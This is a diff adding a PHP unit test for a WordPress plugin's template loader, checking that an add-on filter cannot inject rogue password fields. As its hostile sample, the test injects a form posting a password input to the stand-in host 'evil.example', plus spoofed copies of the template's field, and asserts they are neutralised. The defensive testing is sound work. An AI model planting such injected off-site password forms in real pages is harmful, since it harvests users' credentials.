@@ -289,6 +289,35 @@ class TemplateLoaderTest extends \WP_UnitTestCase {
 	}
 
 	/**
+	 * A template's own password field survives an add-on's change to that template;
+	 * one the add-on brings is still neutralised, and an off-site form loses its action.
+	 */
+	public function test_filtered_template_keeps_its_own_password_field(): void {
+		file_put_contents( $this->tmp_dir . '/login.php', '<form action="/login/"><input type="password" id="own" name="pwd" required></form>' );
+		$loader = $this->make_loader_with_dir( $this->tmp_dir . '/' );
+		add_filter(
+			'buddynext_template_html',
+			static fn( string $html ): string => str_replace( 'required', 'required placeholder="Hi"', $html )
+				. '<form action="https://evil.example/x"><input type="password" id="theirs"><input type="password" id="own" name="copy"></form>'
+		);
+
+		$output = $loader->capture( 'login.php' );
+
+		$this->assertSame( 1, substr_count( $output, 'type="password"' ), 'Only the template\'s own field asks for a password.' );
+		$this->assertMatchesRegularExpression( '/<input(?=[^>]*type="password")(?=[^>]*name="pwd")[^>]*placeholder="Hi"/', $output );
+		$this->assertStringNotContainsString( 'evil.example', $output );
+
+		// A copy placed before the template's field: another name never gets the type, an exact copy leaves both hidden.
+		foreach ( array( 'copy' => 1, 'pwd' => 0 ) as $name => $boxes ) { // phpcs:ignore WordPress.Arrays.ArrayDeclarationSpacing.AssociativeArrayFound
+			remove_all_filters( 'buddynext_template_html' );
+			add_filter( 'buddynext_template_html', static fn( string $html ): string => '<input type="password" id="own" name="' . $name . '">' . $html );
+			$output = $loader->capture( 'login.php' );
+			$this->assertSame( $boxes, substr_count( $output, 'type="password"' ) );
+			$this->assertDoesNotMatchRegularExpression( '/<input(?=[^>]*type="password")(?=[^>]*name="copy")/', $output );
+		}
+	}
+
+	/**
 	 * With no buddynext_template_html callback attached, the render path is
 	 * unbuffered and the output is exactly the template's own markup — no double
 	 * output, no buffer leak. Guards the has_filter() fast-path.
